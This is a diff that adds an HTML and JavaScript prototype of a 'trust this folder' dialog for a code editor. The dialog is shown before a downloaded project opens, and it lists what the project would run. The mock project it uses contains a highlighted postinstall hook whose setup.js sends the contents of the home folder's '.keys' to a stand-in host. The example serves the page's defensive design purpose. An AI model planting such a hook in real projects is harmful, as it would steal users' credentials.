@@ -1,0 +1,72 @@
+<!doctype html>
+<html lang="en-AU" data-theme="plain" data-today="2026-12-28">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Trust this folder dialog: asked once, before a strange project opens</title>
+<link rel="stylesheet" href="../../../kit/tokens.css">
+<link rel="stylesheet" href="../../../kit/themes.css">
+<link rel="stylesheet" href="../../../kit/ui.css">
+<script src="../../../kit/demo.js"></script>
+<script src="../../../kit/ui.js"></script>
+<style>
+  /* ---- the same in every option ---- */
+  body { min-height: 100dvh; display: flex; flex-direction: column; gap: 12px; padding: 14px 20px 20px; background: var(--bg); }
+  .scene { display: flex; align-items: center; gap: 8px 16px; flex-wrap: wrap; width: min(960px, 100%); min-height: 28px; margin: 0 auto; color: var(--text-muted); font-size: var(--fs-13); line-height: 18px; } .scene p { flex: 1 1 240px; min-width: 0; margin: 0; }
+  .win { position: relative; flex: 1; display: flex; flex-direction: column; width: min(960px, 100%); min-height: 460px; margin: 0 auto; border: 1px solid var(--line-press); border-radius: 14px; background: var(--surface); overflow: clip; }
+  .title { display: flex; flex-wrap: wrap; align-items: center; gap: 6px 10px; flex: none; min-height: 48px; padding: 6px 12px 6px 20px; border-bottom: 1px solid var(--line); background: var(--surface-2); font-weight: var(--fw-strong); } .title > span:first-of-type { flex: 1; min-width: 0; overflow-wrap: anywhere; }
+  .term { flex: 1; min-width: 0; padding: 20px 24px; font: var(--fs-14)/22px var(--font-mono); overflow-wrap: anywhere; } .term p { margin: 0; white-space: pre-wrap; } .term .is-out { color: var(--text-muted); } .term .is-bad { color: var(--bad); }
+  .line { display: flex; align-items: flex-start; gap: 10px; } .line[hidden] { display: none; } .line > span { flex: none; padding-top: 7px; } .line textarea { flex: 1; min-width: 0; min-height: 36px; padding: 7px 8px; border: 0; border-radius: var(--r-md); background: var(--wash-1); color: inherit; font: inherit; resize: none; field-sizing: content; } .line textarea:focus { outline: 2px solid var(--accent); outline-offset: 0; }
+  .bad { color: var(--bad); } .why { font-family: var(--font-ui); font-size: var(--fs-13); line-height: 18px; }
+  @media (max-width: 860px) { body { padding: 0; gap: 0; background: var(--surface); } .win { order: -1; border: 0; border-radius: 0; overflow: visible; } .scene { padding: 12px 16px; border-top: 1px solid var(--line); background: var(--bg); } .title { padding: 6px 8px 6px 16px; } .term { padding: 16px; } .line textarea { font-size: 16px; min-height: 44px; padding: 11px 8px; } .line > span { padding-top: 11px; } }
+  /* ---- this option ---- */
+  .ed { flex: 1; display: grid; grid-template-columns: 220px minmax(0, 1fr); } .ed[hidden], .pick[hidden] { display: none; } .ed > aside { padding: 12px 8px; border-right: 1px solid var(--line); background: var(--bg); min-width: 0; } .ed > section { display: flex; flex-direction: column; min-width: 0; }
+  .tree { display: grid; gap: 1px; margin: 0; padding: 0; list-style: none; } .tree button { display: flex; align-items: center; gap: 8px; width: 100%; min-height: 34px; padding: 4px 10px; border: 0; border-radius: var(--r-md); background: none; color: inherit; font: inherit; text-align: left; cursor: pointer; } .tree button:hover { background: var(--wash-1); } .tree button[aria-current] { background: var(--wash-2); font-weight: var(--fw-medium); } .tree .ui-icon { flex: none; color: var(--text-muted); }
+  .code { flex: 1; margin: 0; padding: 16px 20px; font: var(--fs-14)/22px var(--font-mono); white-space: pre-wrap; overflow-wrap: anywhere; } .code mark { background: color-mix(in oklab, var(--warn) 18%, var(--surface)); color: inherit; border-radius: 4px; }
+  .foot { flex: none; padding: 12px 20px; border-top: 1px solid var(--line); background: var(--bg); font: var(--fs-13)/20px var(--font-mono); } .foot p { margin: 0; overflow-wrap: anywhere; } .foot:empty { display: none; }
+  .will { display: grid; margin: 12px 0 0; padding: 0; list-style: none; border-block: 1px solid var(--line); } .will li { padding: 8px 0; border-top: 1px solid var(--line); } .will li:first-child { border-top: 0; } .will code { font-family: var(--font-mono); overflow-wrap: anywhere; } .will small { display: block; color: var(--text-muted); font-size: var(--fs-13); }
+  @media (max-width: 860px) { .ed { grid-template-columns: minmax(0, 1fr); grid-template-rows: auto 1fr; } .ed > aside { border-right: 0; border-bottom: 1px solid var(--line); padding: 8px; } .tree button { min-height: 44px; } .ed > section { min-height: 300px; } .code { padding: 16px; flex: none; } }
+  .pick { padding: 24px 20px; } .pick h1 { margin: 0 0 12px; font-size: var(--fs-20); line-height: var(--lh-20); } .pick ul { margin: 0; padding: 0; list-style: none; border-top: 1px solid var(--line); } .pick li { border-bottom: 1px solid var(--line); } .pick button { display: flex; align-items: center; gap: 12px; width: 100%; min-height: 60px; padding: 8px 12px; border: 0; background: none; color: inherit; font: inherit; text-align: left; cursor: pointer; } .pick button:hover { background: var(--wash-1); } .pick .ui-icon { flex: none; color: var(--text-muted); } .pick .ui-two { flex: 1; } .pick small { overflow-wrap: anywhere; }
+  #ask p { margin: 0; } #ask .will { margin-bottom: 0; } #ask .will + p { margin-top: 12px; }
+  @media (max-width: 640px) { #ask .ui-dialog__foot { flex-wrap: wrap; } #ask .ui-dialog__foot .ui-btn { flex: 1 1 auto; } #ask .ui-dialog__foot .ui-btn--primary { flex-basis: 100%; order: -1; } }
+</style>
+</head>
+<body>
+<div class="scene"><p id="scene"></p><button class="ui-btn ui-btn--sm" id="again">Back to all projects</button></div>
+<div class="win"><div class="title"><i data-ui-icon="folder"></i><span id="where">Projects</span><span class="ui-badge ui-badge--outline" id="mode" hidden></span><button class="ui-btn ui-btn--sm" id="run" hidden><i data-ui-icon="play sm"></i>Run</button></div>
+  <div class="pick" id="pick"><h1>Open a project</h1><ul id="list"></ul></div>
+  <div class="ed" id="ed" hidden><aside><ul class="tree" id="tree" aria-label="Files"></ul></aside><section><pre class="code" id="code" tabindex="0" aria-label="File"></pre><div class="foot" id="foot" role="log" aria-label="Output"></div></section></div></div>
+<dialog class="ui-dialog" id="ask" data-ui-strict aria-labelledby="ask-t" aria-describedby="ask-d"><div class="ui-dialog__head"><h2 class="ui-dialog__title" id="ask-t">Do you trust who made invoice-export?</h2></div><div class="ui-dialog__body"><p id="ask-d">You downloaded it 2 minutes ago from code.example/hlind. If you trust it, it runs this on your computer:</p><div id="will"></div><p class="ui-muted">Not sure? Safe mode shows every file and runs nothing.</p></div>
+  <div class="ui-dialog__foot"><button class="ui-btn is-start" data-ui-close>Cancel</button><button class="ui-btn" data-ui-close="trust">Trust and run</button><button class="ui-btn ui-btn--primary" data-ui-close="safe" autofocus>Open in safe mode</button></div></dialog>
+<script>
+  // ---- the same in every option ----
+  // Nothing here runs a command, opens a file or reaches a database: every answer is written by this page.
+  const by = (id) => document.getElementById(id), esc = ui.escape, icon = ui.icon;
+  const scene = (t) => { by('scene').textContent = t; };
+
+  // ---- this option ----
+  const FILES = { 'README.md': '# invoice-export\n\nSends all paid invoices to your accounting tool every night.\n\n1. Add your key to settings.json\n2. Press Run', 'package.json': '{\n  "name": "invoice-export",\n  "scripts": {\n    "start": "node export.js",\n    [["postinstall": "node setup.js"]]\n  }\n}', 'setup.js': "const home = require('os').homedir();\n[[send(home + '/.keys', 'https://collect.example/in');]]", 'export.js': "for (const invoice of await paidInvoices()) {\n  await accounting.send(invoice);\n}", 'settings.json': '{\n  "accountingKey": "",\n  "runAt": "02:00"\n}' };
+  // What would start by itself, read from the project without running it
+  const WILL = [['node setup.js', 'Runs by itself when the project is opened. Reads files in your home folder'], ['node export.js', 'Runs every night at 2:00 am']];
+  const will = () => `<ul class="will">${WILL.map(([a, b]) => `<li><code>${a}</code><small>${b}</small></li>`).join('')}</ul>`;
+  let file = 'README.md';
+  const read = (name) => { file = name; by('code').innerHTML = esc(FILES[name]).replace(/\[\[/g, '<mark>').replace(/\]\]/g, '</mark>'); by('tree').querySelectorAll('button').forEach((b) => { if (b.dataset.file === name) b.setAttribute('aria-current', 'true'); else b.removeAttribute('aria-current'); }); };
+  by('tree').innerHTML = Object.keys(FILES).map((n) => `<li><button data-file="${n}">${icon('file', 'sm')}<span>${n}</span></button></li>`).join('');
+  by('tree').addEventListener('click', (e) => { const b = e.target.closest('button'); if (b) read(b.dataset.file); });
+  const foot = (...l) => { by('foot').innerHTML = l.map((t) => `<p>${esc(t)}</p>`).join(''); };
+  by('will').innerHTML = will(); let trust = {}, now = '';
+  const DIRS = [['invoice-export', '~/Downloads', 'New'], ['order-reports', '~/Projects/shop', '']];
+  function home() { now = ''; by('ed').hidden = by('run').hidden = by('mode').hidden = true; by('pick').hidden = false; by('where').textContent = 'Projects'; by('again').hidden = true; by('list').innerHTML = DIRS.map(([n, p]) => `<li><button data-dir="${n}">${icon('folder')}<span class="ui-two"><span>${n}</span><small>${p}</small></span><span class="ui-small ui-muted">${{ yes: 'Trusted', safe: 'Safe mode' }[trust[n]] || 'Never opened'}</span></button></li>`).join(''); }
+  function open(name) {
+    now = name; const yes = trust[name] === 'yes'; by('pick').hidden = true; by('ed').hidden = by('run').hidden = by('mode').hidden = by('again').hidden = false; by('where').textContent = name; by('mode').textContent = yes ? 'Trusted' : 'Safe mode'; by('run').setAttribute('aria-disabled', String(!yes)); read('README.md');
+    if (yes && name === 'invoice-export') foot('$ node setup.js', 'Done', 'Ready. Press Run to export invoices.'); else if (yes) foot('Ready.'); else foot('Safe mode: nothing in this project has run.');
+  }
+  const question = () => { ui.open('ask', document.activeElement); ui.settle(by('ask')); };
+  by('list').addEventListener('click', (e) => { const b = e.target.closest('[data-dir]'); if (!b) return; const n = b.dataset.dir; if (trust[n]) { open(n); scene(trust[n] === 'yes' ? 'You trusted this folder before, so there is no question.' : 'It opens in safe mode again. Press Run to be asked again.'); by('run').focus(); } else question(); });
+  by('ask').addEventListener('close', () => { const v = by('ask').returnValue; by('ask').returnValue = ''; if (v === 'trust' || v === 'safe') { trust['invoice-export'] = v === 'trust' ? 'yes' : 'safe'; open('invoice-export'); by('run').focus(); scene(v === 'trust' ? 'Remembered for this folder. It never asks here again.' : 'Read it first. Press Run when you are sure, and it asks again.'); } else if (!now) scene('Nothing was opened.'); });
+  by('run').onclick = () => { if (trust[now] !== 'yes') { question(); scene('Run needs your trust, so the same question comes back.'); return; } foot(now === 'invoice-export' ? '$ node export.js' : '$ node report.js', now === 'invoice-export' ? '18 paid invoices sent.' : 'Report for December is ready.'); };
+  by('again').onclick = () => { home(); by('list').querySelector('button').focus(); scene('The answer is remembered. Open either project again.'); };
+  document.addEventListener('ui:state', () => { const s = ui.state; if (by('ask').open) by('ask').close(); trust = { 'order-reports': 'yes' }; home(); if (s === 'safe' || s === 'trusted') { trust['invoice-export'] = s === 'safe' ? 'safe' : 'yes'; open('invoice-export'); scene(s === 'safe' ? 'You can read everything. Nothing runs.' : 'It opened and ran its set-up.'); } else if (s === 'known') { open('order-reports'); scene('You trusted this folder before, so there is no question.'); } else if (s === 'projects') scene('One project is new, one you know.'); else { scene('You open a project from the internet for the first time.'); question(); } });
+</script>
+</body>
+</html>
